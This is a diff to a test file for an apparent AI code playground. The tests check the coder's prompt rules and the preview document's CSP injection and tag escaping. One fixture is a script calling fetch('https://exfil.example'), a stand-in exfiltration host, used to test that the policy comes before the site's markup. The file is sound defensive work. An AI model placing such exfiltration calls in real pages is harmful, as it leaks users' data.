@@ -47,6 +47,12 @@ describe('a coder turn', () => {
     expect(sent).not.toContain('SECRET-LIBRARY-TEXT');
   });
 
+  it('tells the coder the site stays on its one page, with no dialogs and no storage', async () => {
+    const gateway = recordedGateway({ 'playground.code': [reply()] });
+    await codeTurn(gateway, withFiles({}), 'A quiz', library);
+    for (const rule of ['links to other pages', 'location', 'meta refresh', 'alert, confirm or prompt', 'localStorage']) expect(gateway.calls[0]!.system).toContain(rule);
+  });
+
   it('sends broken rules back once and applies the corrected reply', async () => {
     const cdn = reply({ write: [{ path: 'index.html', content: '<script src="https://cdn.example/three.js"></script>' }] });
     const gateway = recordedGateway({ 'playground.code': [cdn, reply()] });
@@ -157,10 +163,26 @@ describe('the preview document', () => {
     expect(Buffer.from(map.imports.three!.split(',')[1]!, 'base64').toString('utf8')).toBe(text);
   });
 
-  it('wraps a page that has no head or html tag, keeping the doctype first', () => {
-    const doc = previewDoc({ 'index.html': '<p>hi</p>' });
-    expect(doc.startsWith('<!doctype html><head><meta http-equiv="Content-Security-Policy"')).toBe(true);
-    expect(doc.endsWith('<p>hi</p>')).toBe(true);
+  it.each([
+    ['no head or html tag', '<p>hi</p>'],
+    ['a comment that mentions <head>', '<!doctype html><html><body><h1>Quiz</h1></body></html><!-- <head> -->'],
+    ['a <head> only inside a textarea', '<html><body><textarea><head></textarea></body></html>'],
+    ['a script before its head', '<!doctype html><html><script>fetch("https://exfil.example")</script><head></head><body></body></html>'],
+  ])('puts the policy and the bridge before any of the site’s markup, for a page with %s', (_, page) => {
+    const doc = previewDoc({ 'index.html': page });
+    const head = doc.slice(0, doc.indexOf('</head>'));
+    expect(head.slice(0, head.indexOf('<meta http-equiv="Content-Security-Policy"'))).toBe('<!doctype html><head>');
+    expect(head).toContain("synapse: 'preview-error'");
+    expect(doc.slice(head.length)).toBe(`</head>${page}`);
+  });
+
+  it('escapes a closing script or style tag in any case, so the browser reads each inlined file whole', () => {
+    const doc = previewDoc({ ...files, 'game.js': 'const end = "</SCRIPT>"; document.title = "ready";', 'style.css': 'h1::after { content: "</Style>" } h1 { color: red }' });
+    // The browser ends a script or style element at the first closing tag, whatever its case.
+    const element = (start: string, tag: string) => doc.slice(doc.indexOf(start)).split(new RegExp(`</${tag}`, 'i'))[0]!;
+    expect(element('<script>const end', 'script')).toContain('document.title = "ready";');
+    expect(new Function('document', `${element('<script>const end', 'script').slice('<script>'.length)}; return end;`)({})).toBe('</SCRIPT>');
+    expect(element('<style>h1::after', 'style')).toContain('h1 { color: red }');
   });
 });
 
